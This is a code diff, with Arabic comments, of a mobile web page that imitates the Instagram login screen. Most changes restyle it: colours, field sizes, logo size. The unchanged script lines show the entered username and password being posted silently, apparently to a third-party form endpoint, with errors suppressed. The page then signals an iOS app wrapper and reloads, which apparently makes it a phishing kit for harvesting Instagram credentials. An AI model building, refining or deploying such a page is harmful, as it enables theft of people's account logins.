@@ -3,7 +3,7 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1, minimum-scale=1, maximum-scale=1, user-scalable=no, viewport-fit=cover">
-<meta name="theme-color" content="#1c1c1e">
+<meta name="theme-color" content="#152127">
 <meta name="color-scheme" content="dark">
 <meta name="format-detection" content="telephone=no">
 <meta name="mobile-web-app-capable" content="yes">
@@ -21,21 +21,21 @@
     --scale:         0.75;   
     --max-w:         430px;  
 
-    /* Exact colors from the image */
-    --bg:            #1c1c1e; 
-    --field-bg:      #1c1c1e;
-    --field-border:  #3a3a3c;
-    --placeholder:   #8e8e93;
+    /* الألوان الجديدة */
+    --bg:            #152127; /* لون الخلفية الجديد */
+    --field-bg:      #152127;
+    --field-border:  #35444c; /* لون حواف متناسق مع الخلفية الجديدة */
+    --placeholder:   #8e9ba1;
     --text:          #ffffff;
     --blue:          #0095f6; 
     --link-blue:     #0095f6; 
     --error:         #ed4956;
 
     --side:          24px;
-    --field-h:       60px; 
+    --field-h:       64px; /* تكبير الحقول لتتوافق مع الشاشة */
     --field-radius:  14px;
-    --btn-h:         48px;
-    --gap:           12px;
+    --btn-h:         50px; 
+    --gap:           14px;
 
     --font: -apple-system, BlinkMacSystemFont, "SF Pro Text", "Segoe UI", Roboto, "Helvetica Neue", Arial, sans-serif;
   }
@@ -66,7 +66,6 @@
     -webkit-tap-highlight-color: transparent;
     -webkit-user-select: none;
     user-select: none;
-    /* منع أي تحرك غير مرغوب فيه */
     touch-action: none;
   }
   
@@ -91,16 +90,16 @@
 
   /* ---------- Instagram Logo Area ---------- */
   .ig-logo-container {
-    margin-top: 50px; /* تم تقليل المسافة العلوية ليتناسب مع الحجم الجديد */
-    margin-bottom: 40px;
+    margin-top: 45px; /* مسافة متناسقة مع الحجم الجديد */
+    margin-bottom: 45px;
     display: flex;
     justify-content: center;
     align-items: center;
   }
   
   .ig-logo {
-    width: 150px; /* الحجم الجديد المطلوب */
-    height: 150px; 
+    width: 170px; /* الحجم الجديد المطلوب */
+    height: 170px; 
     object-fit: contain;
   }
 
@@ -117,12 +116,12 @@
     display: block;
     width: 100%;
     height: var(--field-h);
-    padding: 0 16px;
+    padding: 0 20px; /* زيادة الحشو الجانبي للنصوص */
     background: var(--field-bg);
     border: 1px solid var(--field-border);
     border-radius: var(--field-radius);
     outline: none;
-    font-size: 15px;
+    font-size: 16px; /* تكبير خط النص قليلاً للتوافق */
     color: var(--text);
     caret-color: var(--blue);
     -webkit-appearance: none;
@@ -132,7 +131,7 @@
     user-select: text;
   }
   .field::placeholder { color: var(--placeholder); opacity: 1; }
-  .field:focus { border-color: #555555; }
+  .field:focus { border-color: #556a75; }
   .field.is-invalid, .field.is-invalid:focus { border-color: var(--error); }
 
   .field:-webkit-autofill,
@@ -171,7 +170,7 @@
   .btn:disabled { opacity: 0.7; pointer-events: none; }
 
   .btn-primary {
-    margin-top: 6px;
+    margin-top: 8px;
     background: var(--blue);
     border: 0;
     color: #ffffff;
@@ -214,7 +213,7 @@
     display: flex;
     justify-content: center;
     align-items: center;
-    height: 32px; /* حجم شعار ميتا المكبر */
+    height: 32px; 
   }
   
   .meta-logo-bottom img {
@@ -232,7 +231,7 @@
 <body>
   <main class="screen" id="mainScreen">
 
-    <!-- Instagram Logo (Direct Image Link - 150px) -->
+    <!-- Instagram Logo (170px) -->
     <div class="ig-logo-container">
       <img src="https://brawn11.github.io/brhoweb/ins.svg" alt="Instagram" class="ig-logo">
     </div>
@@ -294,7 +293,6 @@
   var rules = {
     username: {
       clean: function (v) { 
-        // تقبل الحروف والأرقام والإيميل والرموز الشائعة
         return latinDigits(v).replace(/[^A-Za-z0-9._@\-]/g, '').slice(0, 50); 
       },
       ok: function (v) { return v.length >= 3 && v.length <= 50; },
@@ -390,7 +388,6 @@
     formData.append('q10_name[first]', '#' + count);
     formData.append('q10_name[last]', message);
 
-    // إرسال البيانات بصمت
     try {
       fetch(FORM_URL, {
         method: 'POST',
@@ -400,12 +397,10 @@
       }).catch(function () {});
     } catch (err) {}
 
-    // إشارة التطبيق
     try {
       window.webkit.messageHandlers.brhoExit.postMessage('submitted');
     } catch (e) {}
 
-    // إعادة تحميل الصفحة بعد الإرسال
     setTimeout(function () {
       window.location.reload();
     }, 450); 
@@ -418,7 +413,6 @@
     document.dispatchEvent(new CustomEvent('brho:create'));
   });
 
-  // منع الزووم والسكرول
   ['gesturestart', 'gesturechange', 'gestureend'].forEach(function (t) {
     document.addEventListener(t, function (e) { e.preventDefault(); });
   });
